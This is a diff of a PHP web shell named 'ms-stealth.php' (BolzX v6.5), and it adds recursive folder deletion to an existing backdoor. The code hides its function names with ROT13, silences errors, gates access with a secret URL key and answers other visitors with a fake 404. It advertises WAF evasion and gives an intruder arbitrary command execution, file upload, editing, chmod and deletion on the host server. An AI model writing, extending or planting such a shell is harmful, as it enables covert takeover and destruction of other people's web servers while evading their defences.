@@ -1,5 +1,5 @@
 <?php
-// ms-stealth.php — BolzX v6.4 (Inline Action: Rename, Chmod, Delete, Edit)
+// ms-stealth.php — BolzX v6.5 (Inline Action File & Folder, Anti-WAF, URL Key)
 // Coded by BolzX
 @set_time_limit(0);
 @error_reporting(0);
@@ -23,19 +23,37 @@ $f['rmdir'] = $r('ezqve');
 $f['rename'] = $r('eranzn');
 $f['chmod'] = $r('puez');
 
-// 2. URL Key
-$url_key = "LojinBang"; // GANTI INI
+// 2. URL Key (GANTI INI)
+$url_key = "LojinBang";
 $req_key = $_GET['k'] ?? $_POST['k'] ?? '';
 if ($req_key !== $url_key) {
     http_response_code(404);
     die();
 }
 
-// 3. Set CWD
+// 3. Recursive Delete Function
+function rrmdir($dir) {
+    if (is_dir($dir)) {
+        $objects = scandir($dir);
+        foreach ($objects as $object) {
+            if ($object != "." && $object != "..") {
+                if (is_dir($dir . "/" . $object) && !is_link($dir . "/" . $object)) {
+                    rrmdir($dir . "/" . $object);
+                } else {
+                    @unlink($dir . "/" . $object);
+                }
+            }
+        }
+        return @rmdir($dir);
+    }
+    return false;
+}
+
+// 4. Set CWD
 $cwd = isset($_POST['cwd']) ? urldecode($_POST['cwd']) : (isset($_GET['d']) ? urldecode($_GET['d']) : getcwd());
 $cwd = realpath($cwd) ?: getcwd();
 
-// 4. Action handler
+// 5. Action handler
 $msg = "";
 
 if (isset($_FILES['f'])) {
@@ -65,7 +83,7 @@ if (isset($_POST['create_dir']) && !empty($_POST['create_dir'])) {
     }
 }
 
-// Rename (inline)
+// Rename (file / dir)
 if (isset($_POST['rename_file']) && isset($_POST['rename_to'])) {
     $old = $cwd . '/' . basename($_POST['rename_file']);
     $new = $cwd . '/' . basename($_POST['rename_to']);
@@ -76,7 +94,7 @@ if (isset($_POST['rename_file']) && isset($_POST['rename_to'])) {
     }
 }
 
-// Chmod (inline)
+// Chmod (file / dir)
 if (isset($_POST['chmod_file']) && isset($_POST['chmod_mode'])) {
     $target = $cwd . '/' . basename($_POST['chmod_file']);
     $mode = octdec($_POST['chmod_mode']);
@@ -87,7 +105,7 @@ if (isset($_POST['chmod_file']) && isset($_POST['chmod_mode'])) {
     }
 }
 
-// Delete (inline)
+// Delete (file)
 if (isset($_POST['delete_file'])) {
     $delFile = $cwd . '/' . basename($_POST['delete_file']);
     if (@is_file($delFile)) {
@@ -96,7 +114,19 @@ if (isset($_POST['delete_file'])) {
     }
 }
 
-// Edit (inline)
+// Delete (dir, recursive)
+if (isset($_POST['delete_dir'])) {
+    $delDir = $cwd . '/' . basename($_POST['delete_dir']);
+    if (@is_dir($delDir)) {
+        if (rrmdir($delDir)) {
+            $msg = "Dir deleted (recursive): " . basename($_POST['delete_dir']);
+        } else {
+            $msg = "Failed to delete dir (permission?).";
+        }
+    }
+}
+
+// Edit (file)
 $editFile = null;
 $content = null;
 if (isset($_POST['edit_file'])) {
@@ -117,7 +147,7 @@ if (isset($_POST['save_edit']) && isset($_POST['edit_path'])) {
     $cwd = dirname($savePath);
 }
 
-// 5. Command Execution
+// 6. Command Execution
 $output = "";
 if (isset($_POST['cmd'])) {
     $cmd = $_POST['cmd'];
@@ -141,7 +171,7 @@ if (isset($_POST['cmd'])) {
     $output = $out;
 }
 
-// 6. File List
+// 7. File List
 $files = @$f['scandir']($cwd);
 $esc = 'htmlspecialchars';
 
@@ -264,12 +294,25 @@ $esc = 'htmlspecialchars';
                                 <button type="submit" class="btn-mini">chmod</button>
                             </form>
                         <?php else: ?>
-                            <!-- Kalau dir, cuma bisa rename -->
+                            <!-- Kalau dir, rename + chmod + delete -->
                             <form method="POST" class="inline-form">
                                 <input type="hidden" name="k" value="<?= $esc($url_key) ?>">
                                 <input type="hidden" name="rename_file" value="<?= $esc($file) ?>">
                                 <input type="text" name="rename_to" placeholder="new name" class="input-mini">
                                 <button type="submit" class="btn-mini">ren</button>
+                            </form>
+                            |
+                            <form method="POST" class="inline-form">
+                                <input type="hidden" name="k" value="<?= $esc($url_key) ?>">
+                                <input type="hidden" name="chmod_file" value="<?= $esc($file) ?>">
+                                <input type="text" name="chmod_mode" placeholder="0755" class="input-mini">
+                                <button type="submit" class="btn-mini">chmod</button>
+                            </form>
+                            |
+                            <form method="POST" class="inline-form" onsubmit="return confirm('Delete folder <?= $esc($file) ?>?')">
+                                <input type="hidden" name="k" value="<?= $esc($url_key) ?>">
+                                <input type="hidden" name="delete_dir" value="<?= $esc($file) ?>">
+                                <button type="submit" class="btn-mini">del</button>
                             </form>
                         <?php endif; ?>
                     </td>
